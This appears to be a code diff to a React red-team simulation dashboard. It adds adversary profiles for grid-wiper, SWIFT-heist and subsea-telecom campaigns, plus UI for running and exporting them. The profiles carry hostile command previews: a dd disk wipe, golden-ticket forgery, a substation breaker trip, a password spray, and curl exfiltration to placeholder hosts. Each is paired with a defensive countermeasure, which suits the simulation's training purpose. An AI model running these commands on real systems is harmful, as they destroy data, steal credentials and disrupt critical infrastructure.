@@ -19,6 +19,8 @@ import {
   Layers,
   Eye,
   Radio,
+  Globe,
+  Download,
 } from 'lucide-react';
 import {
   collection,
@@ -464,6 +466,322 @@ const ADVERSARY_PROFILES: AdversaryProfile[] = [
         blueTeamCountermeasure: 'Cap query limits (<=100) and apply sliding-window token bucket rate limits.',
       },
     ],
+  },
+  {
+    id: 'sandworm-grid-wiper',
+    codeName: 'OP-GRID-BLACKOUT-2026',
+    actorGroup: 'Sandworm / APT44 (Destructive Grid & Wiper Unit)',
+    originMotivation: 'Geopolitical wartime energy-grid disruption & destructive disk wiper',
+    targetScope: 'EU Substation IEC 60870-5-104 SCADA & Regional BGP Peering',
+    doraTlptCategory: 'NIS2 Art. 21 & French LPM OIV Energy Grid Crisis Exercise',
+    socScenarioId: 'scenario-ransomware',
+    mitreSummary: 'TA0001 Initial Access, TA0005 Defense Evasion, TA0008 Lateral Movement, TA0040 Destructive Impact',
+    steps: [
+      {
+        id: 'sw1',
+        order: 1,
+        tactic: 'Initial Access',
+        techniqueId: 'T1190',
+        techniqueName: 'Edge Perimeter Router & BGP Peering Hijack Probe',
+        commandPreview: 'bgpsim announce --prefix 198.51.100.0/24 --origin-spoof AS44812',
+        defenseLayer: 'Perimeter PF/eBPF',
+        baseBlockProbability: 0.91,
+        baseDetectionSeconds: 6,
+        blueTeamCountermeasure: 'Enforce RPKI ROV Invalid Drop + OpenBSD bgpd strict prefix filters.',
+      },
+      {
+        id: 'sw2',
+        order: 2,
+        tactic: 'Credential Access',
+        techniqueId: 'T1003.003',
+        techniqueName: 'Domain Controller AD / Kerberos Golden Ticket Forgery',
+        commandPreview: 'rubeus golden /rc4:krbtgt_hash /domain:grid.sovereign.eu',
+        defenseLayer: 'ZTNA / IAM',
+        baseBlockProbability: 0.84,
+        baseDetectionSeconds: 14,
+        blueTeamCountermeasure: 'Eliminate standing Tier-0 domain admins; enforce FIDO2 AAL3 + JIT PAM.',
+      },
+      {
+        id: 'sw3',
+        order: 3,
+        tactic: 'Lateral Movement',
+        techniqueId: 'T1021.002',
+        techniqueName: 'GPO-Orchestrated OT Jump-Host Pivot Across DMZ',
+        commandPreview: 'gpupdate /force -> deploy caddy_wiper_stage2.exe to OT-HMI',
+        defenseLayer: 'NSX-T DFW/ATP',
+        baseBlockProbability: 0.88,
+        baseDetectionSeconds: 9,
+        blueTeamCountermeasure: 'Hardware optical data-diode & NSX-T DFW default-deny IT-to-OT GPO paths.',
+      },
+      {
+        id: 'sw4',
+        order: 4,
+        tactic: 'Defense Evasion',
+        techniqueId: 'T1562.001',
+        techniqueName: 'Signed Vulnerable Kernel Driver (BYOVD) EDR Tamper',
+        commandPreview: 'sc create kd_bypass binPath=C:\\Temp\\vuln_drv.sys type=kernel',
+        defenseLayer: 'EDR Kernel LSM',
+        baseBlockProbability: 0.89,
+        baseDetectionSeconds: 7,
+        blueTeamCountermeasure: 'HarfangLab / Linux IMA kernel driver blocklist & TPM measured boot.',
+      },
+      {
+        id: 'sw5',
+        order: 5,
+        tactic: 'Execution',
+        techniqueId: 'T0855',
+        techniqueName: 'Unauthorized IEC 60870-5-104 Substation Breaker Trip',
+        commandPreview: 'iec104-cmd --asdu 45 --ioa 1024 --state OPEN --target 10.99.4.12',
+        defenseLayer: 'NSX-T DFW/ATP',
+        baseBlockProbability: 0.77,
+        baseDetectionSeconds: 18,
+        blueTeamCountermeasure: 'Nozomi Guardian OT DPI flags anomalous IEC-104 ASDU commands & isolates PLC.',
+      },
+      {
+        id: 'sw6',
+        order: 6,
+        tactic: 'Exfiltration',
+        techniqueId: 'T1485',
+        techniqueName: 'MBR / Partition Table Destructive Wiper Finalization',
+        commandPreview: 'dd if=/dev/zero of=/dev/nvme0n1 bs=1M count=64 conv=notrunc',
+        defenseLayer: 'EDR Kernel LSM',
+        baseBlockProbability: 0.93,
+        baseDetectionSeconds: 4,
+        blueTeamCountermeasure: 'Kernel LSM raw-block-device write block + immutable WORM air-gapped recovery.',
+      },
+    ],
+  },
+  {
+    id: 'lazarus-swift-treasury',
+    codeName: 'OP-SWIFT-TREASURY-HEIST',
+    actorGroup: 'Lazarus / Diamond Sleet (Financial State Intrusion)',
+    originMotivation: 'Sanctions-evasion liquidity theft & clearing HSM compromise',
+    targetScope: 'SWIFT Alliance / SEPA Instant Settlement & CI/CD Pipeline',
+    doraTlptCategory: 'DORA Art. 26 TLPT — Tier-1 Financial Clearing & Treasury',
+    socScenarioId: 'scenario-c2-lateral',
+    mitreSummary: 'TA0001 Initial Access, TA0002 Execution, TA0006 Credential Access, TA0010 Exfiltration',
+    steps: [
+      {
+        id: 'lz1',
+        order: 1,
+        tactic: 'Initial Access',
+        techniqueId: 'T1195.001',
+        techniqueName: 'Compromised Open-Source Dependency in Treasury CI/CD',
+        commandPreview: 'git pull origin deps/iso20022-validator -> malicious postbuild',
+        defenseLayer: 'EDR Kernel LSM',
+        baseBlockProbability: 0.85,
+        baseDetectionSeconds: 11,
+        blueTeamCountermeasure: 'Enforce CycloneDX SBOM attestation & pinned reproducible build hashes.',
+      },
+      {
+        id: 'lz2',
+        order: 2,
+        tactic: 'Execution',
+        techniqueId: 'T1055.012',
+        techniqueName: 'Process Hollowing Inside Signed Java Clearing Daemon',
+        commandPreview: 'ptrace(PTRACE_POKETEXT) -> swift_alliance_connector_pid',
+        defenseLayer: 'EDR Kernel LSM',
+        baseBlockProbability: 0.9,
+        baseDetectionSeconds: 8,
+        blueTeamCountermeasure: 'eBPF LSM ptrace containment + strict seccomp-bpf memory execution guard.',
+      },
+      {
+        id: 'lz3',
+        order: 3,
+        tactic: 'Credential Access',
+        techniqueId: 'T1552.004',
+        techniqueName: 'PKCS#11 HSM Signing Token & Vault Lease Harvest',
+        commandPreview: 'pkcs11-tool --module libCryptoki2.so --sign --pin-harvest',
+        defenseLayer: 'ZTNA / IAM',
+        baseBlockProbability: 0.88,
+        baseDetectionSeconds: 10,
+        blueTeamCountermeasure: 'Thales Luna HSM 2-of-3 M-of-N physical quorum blocks headless signing.',
+      },
+      {
+        id: 'lz4',
+        order: 4,
+        tactic: 'Defense Evasion',
+        techniqueId: 'T1036.005',
+        techniqueName: 'Masqueraded ISO 20022 pacs.008 Reconciliation Message',
+        commandPreview: 'POST /sepa/inst/pacs008 amount=48500000 currency=EUR',
+        defenseLayer: 'NSX-T DFW/ATP',
+        baseBlockProbability: 0.82,
+        baseDetectionSeconds: 15,
+        blueTeamCountermeasure: 'L7 DPI schema integrity check + out-of-band four-eyes treasury sign-off.',
+      },
+      {
+        id: 'lz5',
+        order: 5,
+        tactic: 'Lateral Movement',
+        techniqueId: 'T1021.004',
+        techniqueName: 'Cross-Enclave Bastion Pivot via Stolen SSH Agent',
+        commandPreview: 'ssh -A treasury-ops@10.240.88.10 "curl hsm-proxy:5696"',
+        defenseLayer: 'ZTNA / IAM',
+        baseBlockProbability: 0.92,
+        baseDetectionSeconds: 6,
+        blueTeamCountermeasure: 'Disable SSH agent forwarding; enforce 15m JIT PAM certs bound to FIDO2.',
+      },
+      {
+        id: 'lz6',
+        order: 6,
+        tactic: 'Exfiltration',
+        techniqueId: 'T1041',
+        techniqueName: 'Encrypted Steganographic Telemetry Egress Over HTTPS',
+        commandPreview: 'curl -X POST https://cdn-relay-apac[.]invalid/metrics.png',
+        defenseLayer: 'Perimeter PF/eBPF',
+        baseBlockProbability: 0.79,
+        baseDetectionSeconds: 19,
+        blueTeamCountermeasure: 'Strict egress SNI/ASN allowlisting at OpenBSD PF & Darktrace anomaly drop.',
+      },
+    ],
+  },
+  {
+    id: 'muddywater-subsea-satcom',
+    codeName: 'OP-SUBSEA-SATCOM-DISRUPTION',
+    actorGroup: 'MuddyWater / CyberAv3ngers (Maritime & Telecom Hybrid Unit)',
+    originMotivation: 'Subsea fiber landing station, port PLC & GNSS/Satcom hybrid disruption',
+    targetScope: 'Coastal Cable Landing Station, Maritime ECDIS & LEO Satcom Edge',
+    doraTlptCategory: 'LPM OIV Telecom / Maritime & IACS UR E26 Hybrid Stress Test',
+    socScenarioId: 'scenario-dns-tunnel',
+    mitreSummary: 'TA0001 Initial Access, TA0003 Persistence, TA0008 Lateral Movement, TA0040 Telecom Impact',
+    steps: [
+      {
+        id: 'mw1',
+        order: 1,
+        tactic: 'Initial Access',
+        techniqueId: 'T1190',
+        techniqueName: 'Exposed Industrial Edge PLC / Satcom Modem Zero-Day',
+        commandPreview: 'POST /cgi-bin/satcom_mgmt.cgi cmd=reverse_tls_shell',
+        defenseLayer: 'Perimeter PF/eBPF',
+        baseBlockProbability: 0.87,
+        baseDetectionSeconds: 9,
+        blueTeamCountermeasure: 'Zero-Trust outbound-only WireGuard ML-KEM-768 tunnel; zero exposed MGMT.',
+      },
+      {
+        id: 'mw2',
+        order: 2,
+        tactic: 'Execution',
+        techniqueId: 'T1219',
+        techniqueName: 'Legitimate RMM Tool Abuse on Maritime Port Terminal',
+        commandPreview: 'rmm-agent.exe --connect relay-me-09[.]invalid --silent',
+        defenseLayer: 'EDR Kernel LSM',
+        baseBlockProbability: 0.83,
+        baseDetectionSeconds: 13,
+        blueTeamCountermeasure: 'Application allowlisting blocks unauthorized RMM binaries on OIV nodes.',
+      },
+      {
+        id: 'mw3',
+        order: 3,
+        tactic: 'Credential Access',
+        techniqueId: 'T1110.003',
+        techniqueName: 'Multi-Carrier RADIUS / TACACS+ Network Gear Password Spray',
+        commandPreview: 'hydra -L ops_users.txt -P seasonal.txt 10.88.0.1 tacacs',
+        defenseLayer: 'ZTNA / IAM',
+        baseBlockProbability: 0.94,
+        baseDetectionSeconds: 5,
+        blueTeamCountermeasure: 'Replace legacy TACACS passwords with short-lived mTLS + FIDO2 PAM.',
+      },
+      {
+        id: 'mw4',
+        order: 4,
+        tactic: 'Defense Evasion',
+        techniqueId: 'T1071.004',
+        techniqueName: 'Covert DNS-over-HTTPS C2 Through Satcom Backhaul',
+        commandPreview: 'doh-client --resolver 198.18.44.9 --beacon-jitter 45s',
+        defenseLayer: 'Perimeter PF/eBPF',
+        baseBlockProbability: 0.81,
+        baseDetectionSeconds: 16,
+        blueTeamCountermeasure: 'Force all DNS through sovereign Unbound RPZ; block rogue DoH ASNs.',
+      },
+      {
+        id: 'mw5',
+        order: 5,
+        tactic: 'Lateral Movement',
+        techniqueId: 'T0886',
+        techniqueName: 'DWDM Optical Amplifier & Cable Station SNMPv2 Write Pivot',
+        commandPreview: 'snmpset -v2c -c private 10.88.12.4 .1.3.6.1.4.1.opticalTxPower i 0',
+        defenseLayer: 'NSX-T DFW/ATP',
+        baseBlockProbability: 0.9,
+        baseDetectionSeconds: 8,
+        blueTeamCountermeasure: 'Ban SNMPv1/v2c; enforce SNMPv3 AuthPriv + out-of-band optical VLAN isolation.',
+      },
+      {
+        id: 'mw6',
+        order: 6,
+        tactic: 'Exfiltration',
+        techniqueId: 'T0814',
+        techniqueName: 'GNSS Spoofing & Optical Routing Table Exfiltration',
+        commandPreview: 'gnss-sim --spoof-offset 14nm && curl -T bgp_routes.json drop[.]invalid',
+        defenseLayer: 'ZTNA / IAM',
+        baseBlockProbability: 0.78,
+        baseDetectionSeconds: 20,
+        blueTeamCountermeasure: 'IMU cross-check alert + ETSI QKD 014 optical link loss containment.',
+      },
+    ],
+  },
+];
+
+interface GeopoliticalTheaterDef {
+  id: string;
+  theater: string;
+  escalationLevel: 'CRITICAL' | 'ELEVATED' | 'HIGH';
+  profileId: string;
+  actorSummary: string;
+  criticalSectors: string;
+  mandate: string;
+  briefingNote: string;
+}
+
+const GEOPOLITICAL_THEATERS: GeopoliticalTheaterDef[] = [
+  {
+    id: 'geo-eeu-grid',
+    theater: 'Eastern Europe · Energy & Grid Warfare',
+    escalationLevel: 'CRITICAL',
+    profileId: 'sandworm-grid-wiper',
+    actorSummary: 'Sandworm / APT44',
+    criticalSectors: 'Power Substations · IEC-104 SCADA · Regional IXPs',
+    mandate: 'NIS2 Art. 21 · LPM OIV Energy',
+    briefingNote: 'Wartime wiper + substation breaker manipulation & BGP peering hijacks targeting European grid resilience.',
+  },
+  {
+    id: 'geo-indopac-ot',
+    theater: 'Indo-Pacific · Pre-Positioned OT & Telecom',
+    escalationLevel: 'CRITICAL',
+    profileId: 'volt-typhoon-ot',
+    actorSummary: 'Volt Typhoon',
+    criticalSectors: 'Edge Routers · Purdue L2 SCADA · Water & Transport',
+    mandate: 'IEC 62443 · NIS2 Critical Infra',
+    briefingNote: 'Stealthy living-off-the-land edge router persistence staged for strategic crisis activation.',
+  },
+  {
+    id: 'geo-me-maritime',
+    theater: 'Middle East & Med · Subsea & Maritime',
+    escalationLevel: 'HIGH',
+    profileId: 'muddywater-subsea-satcom',
+    actorSummary: 'MuddyWater / CyberAv3ngers',
+    criticalSectors: 'Subsea Fiber Landing · Port PLCs · LEO Satcom / GNSS',
+    mandate: 'LPM OIV Telecom · IACS UR E26',
+    briefingNote: 'Hybrid attacks combining industrial PLC compromise, RMM abuse, and maritime GNSS/Satcom disruption.',
+  },
+  {
+    id: 'geo-transatlantic-fin',
+    theater: 'Global Financial · SWIFT & Treasury',
+    escalationLevel: 'HIGH',
+    profileId: 'lazarus-swift-treasury',
+    actorSummary: 'Lazarus / Diamond Sleet',
+    criticalSectors: 'SWIFT / SEPA Clearing · HSM Signing · CI/CD Supply Chain',
+    mandate: 'DORA Art. 26 TLPT · PCI-DSS v4.0.1',
+    briefingNote: 'State-directed financial supply-chain intrusion targeting treasury clearing and PKCS#11 signing quorums.',
+  },
+  {
+    id: 'geo-eu-sovereign-id',
+    theater: 'EU Sovereign Cloud · Identity & Espionage',
+    escalationLevel: 'ELEVATED',
+    profileId: 'apt29-midnight',
+    actorSummary: 'APT29 / Midnight Blizzard',
+    criticalSectors: 'OIDC / Identity Planes · Sovereign Cloud · Diplomatic',
+    mandate: 'DORA Art. 9 · SecNumCloud 3.2',
+    briefingNote: 'Persistent OAuth/OIDC token harvesting and low-jitter TLS 1.3 domain-fronting espionage.',
   },
 ];
 
@@ -1155,6 +1473,75 @@ export const RedTeamOperationsCenter: React.FC<RedTeamOperationsCenterProps> = (
     runProfileSimulation(selectedProfile);
   };
 
+  const handleLaunchGeopoliticalTheater = (profileId: string) => {
+    const matched = ADVERSARY_PROFILES.find((p) => p.id === profileId);
+    if (!matched) return;
+    setSelectedProfileId(matched.id);
+    window.setTimeout(() => {
+      runProfileSimulation(matched);
+    }, 30);
+  };
+
+  const handleExportGeopoliticalDossier = async () => {
+    const payloadCore = {
+      schema: 'AEGISCORE_GEOPOLITICAL_REDTEAM_DOSSIER_V1',
+      generatedAtUtc: new Date().toISOString(),
+      executionMode,
+      activeFleetSummary: {
+        firewallsEnforcingOrMonitoring: firewalls.filter(
+          (f) => f.status === 'enforcing' || f.status === 'monitoring'
+        ).length,
+        totalFirewalls: firewalls.length,
+        edrSensorsOnline: edrSensors.filter((s) => s.status === 'online').length,
+        totalEdrSensors: edrSensors.length,
+      },
+      coveredGeopoliticalTheaters: GEOPOLITICAL_THEATERS,
+      adversaryCampaignCatalog: ADVERSARY_PROFILES.map((p) => ({
+        id: p.id,
+        codeName: p.codeName,
+        actorGroup: p.actorGroup,
+        doraTlptCategory: p.doraTlptCategory,
+        stepCount: p.steps.length,
+        mitreSummary: p.mitreSummary,
+      })),
+      latestRunSummary: {
+        profile: selectedProfile.codeName,
+        actorGroup: selectedProfile.actorGroup,
+        stepVerdicts: stepResults.map((s) => ({
+          order: s.order,
+          techniqueId: s.techniqueId,
+          tactic: s.tactic,
+          defenseLayer: s.defenseLayer,
+          verdict: s.verdict,
+          mttdSec: s.observedMttdSec,
+        })),
+      },
+    };
+    const digestBuf = await crypto.subtle.digest(
+      'SHA-256',
+      new TextEncoder().encode(JSON.stringify(payloadCore))
+    );
+    const sha256Seal = Array.from(new Uint8Array(digestBuf))
+      .map((b) => b.toString(16).padStart(2, '0'))
+      .join('');
+    const signedPayload = { ...payloadCore, sha256Seal };
+    const blob = new Blob([JSON.stringify(signedPayload, null, 2)], {
+      type: 'application/json;charset=utf-8',
+    });
+    const url = URL.createObjectURL(blob);
+    const a = document.createElement('a');
+    a.href = url;
+    a.download = `aegiscore-geopolitical-redteam-dossier-${new Date().toISOString().slice(0, 10)}.json`;
+    document.body.appendChild(a);
+    a.click();
+    a.remove();
+    URL.revokeObjectURL(url);
+    setPersistenceBanner({
+      type: 'success',
+      message: `Exported Board Geopolitical Red Team Dossier (SHA-256: ${sha256Seal.slice(0, 16)}…).`,
+    });
+  };
+
   const handleExecuteCustomScenario = (payload: CustomEmulationScenarioPayload) => {
     const customProf: AdversaryProfile = {
       id: 'custom-builder-chain',
@@ -1354,12 +1741,91 @@ export const RedTeamOperationsCenter: React.FC<RedTeamOperationsCenterProps> = (
             </button>
             <button
               type="button"
+              onClick={() => void handleExportGeopoliticalDossier()}
+              className="px-3 py-2 rounded-lg bg-slate-800 hover:bg-slate-700 border border-slate-700 text-cyan-300 text-xs font-mono font-semibold flex items-center gap-1.5 transition-colors cursor-pointer whitespace-nowrap"
+            >
+              <Download className="w-3.5 h-3.5" />
+              <span>Board Dossier (.json)</span>
+            </button>
+            <button
+              type="button"
               onClick={handleResetSimulation}
               className="px-3 py-2 rounded-lg bg-slate-800 hover:bg-slate-700 border border-slate-700 text-slate-300 text-xs font-medium flex items-center gap-1.5 transition-colors cursor-pointer"
             >
               <RotateCcw className="w-3.5 h-3.5" />
               Reset
             </button>
+          </div>
+        </div>
+
+        {/* 2026 Geopolitical Threat Theater & Escalation Readiness Matrix */}
+        <div className="mt-5 pt-5 border-t border-slate-800 space-y-3">
+          <div className="flex flex-wrap items-center justify-between gap-2 text-xs">
+            <div className="flex items-center gap-2 font-mono font-bold text-slate-100">
+              <Globe className="w-4 h-4 text-red-400 shrink-0" />
+              <span>Active Geopolitical Threat Theaters &amp; Sovereign Crisis Readiness</span>
+            </div>
+            <span className="font-mono text-[11px] text-slate-400">
+              {GEOPOLITICAL_THEATERS.length} Priority Flashpoints · Click any theater to load &amp; run DORA/LPM kill-chain
+            </span>
+          </div>
+
+          <div className="grid grid-cols-1 md:grid-cols-2 xl:grid-cols-5 gap-3">
+            {GEOPOLITICAL_THEATERS.map((gt) => {
+              const isSelected = selectedProfileId === gt.profileId;
+              return (
+                <div
+                  key={gt.id}
+                  className={`p-3.5 rounded-lg border flex flex-col justify-between space-y-2.5 transition-colors ${
+                    isSelected
+                      ? 'bg-red-950/30 border-red-500/70'
+                      : 'bg-slate-950/75 border-slate-800 hover:border-slate-700'
+                  }`}
+                >
+                  <div className="space-y-1.5">
+                    <div className="flex items-center justify-between gap-1 text-[10px] font-mono">
+                      <span
+                        className={`font-bold ${
+                          gt.escalationLevel === 'CRITICAL'
+                            ? 'text-rose-400'
+                            : gt.escalationLevel === 'HIGH'
+                              ? 'text-amber-400'
+                              : 'text-cyan-300'
+                        }`}
+                      >
+                        {gt.escalationLevel} POSTURE
+                      </span>
+                      <span className="text-slate-500 truncate">{gt.actorSummary}</span>
+                    </div>
+                    <div className="text-xs font-bold text-slate-100 leading-snug">
+                      {gt.theater}
+                    </div>
+                    <div className="text-[11px] text-slate-400 leading-relaxed">
+                      {gt.briefingNote}
+                    </div>
+                  </div>
+
+                  <div className="pt-2 border-t border-slate-800/80 space-y-2">
+                    <div className="text-[10px] font-mono text-slate-500 truncate">
+                      {gt.mandate}
+                    </div>
+                    <button
+                      type="button"
+                      disabled={isRunning}
+                      onClick={() => handleLaunchGeopoliticalTheater(gt.profileId)}
+                      className={`w-full py-1.5 px-2.5 rounded text-[11px] font-mono font-semibold flex items-center justify-center gap-1.5 transition-colors cursor-pointer disabled:opacity-50 ${
+                        isSelected
+                          ? 'bg-red-600 hover:bg-red-500 text-white'
+                          : 'bg-slate-900 hover:bg-slate-800 border border-slate-700 text-slate-200 hover:text-cyan-300'
+                      }`}
+                    >
+                      <Play className="w-3 h-3" />
+                      <span>{isSelected && isRunning ? 'Running...' : 'Run Theater Test'}</span>
+                    </button>
+                  </div>
+                </div>
+              );
+            })}
           </div>
         </div>
 
